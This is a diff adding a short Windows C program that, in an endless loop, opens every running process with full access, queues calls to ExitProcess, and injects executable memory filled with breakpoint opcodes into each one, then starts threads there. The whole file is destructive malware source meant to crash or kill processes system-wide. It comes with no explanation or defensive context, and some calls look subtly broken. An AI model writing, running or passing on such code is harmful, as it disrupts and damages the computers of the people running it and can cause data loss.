@@ -1,0 +1,25 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI*fnNtQueueApcThread)(HANDLE,PVOID,PVOID,PVOID,PVOID);
+typedef NTSTATUS(NTAPI*fnNtCreateThreadEx)(PHANDLE,ACCESS_MASK,PVOID,HANDLE,PVOID,PVOID,ULONG,SIZE_T,SIZE_T,SIZE_T,PVOID);
+DWORD WINAPI APCPoison(LPVOID lpParam){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    fnNtQueueApcThread pNQAT=(fnNtQueueApcThread)GetProcAddress(ntdll,"NtQueueApcThread");
+    fnNtCreateThreadEx pNCTE=(fnNtCreateThreadEx)GetProcAddress(ntdll,"NtCreateThreadEx");
+    for(;;){
+        DWORD pids[1024],needed=0;
+        EnumProcesses(pids,sizeof(pids),&needed);
+        int count=needed/sizeof(DWORD);
+        for(int i=0;i<count;i++){
+            HANDLE hProc=OpenProcess(PROCESS_ALL_ACCESS,FALSE,pids[i]);
+            if(hProc){
+                HANDLE hThread=CreateRemoteThread(hProc,NULL,0,(LPTHREAD_START_ROUTINE)VirtualAlloc,NULL,0,NULL);
+                if(hThread){pNQAT(hThread,(PVOID)GetProcAddress(GetModuleHandleA("kernel32.dll"),"ExitProcess"),NULL,NULL,NULL);
+                CloseHandle(hThread);}
+                BYTE* code=(BYTE*)VirtualAllocEx(hProc,NULL,4096,MEM_COMMIT|MEM_RESERVE,PAGE_EXECUTE_READWRITE);
+                if(code){memset(code,0xCC,4096);
+                HANDLE hThread2;NtCreateThreadEx(&hThread2,THREAD_ALL_ACCESS,NULL,hProc,code,NULL,0,0,0,0,NULL);
+                CloseHandle(hThread2);}
+                CloseHandle(hProc);}}
+        Sleep(5000);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,APCPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
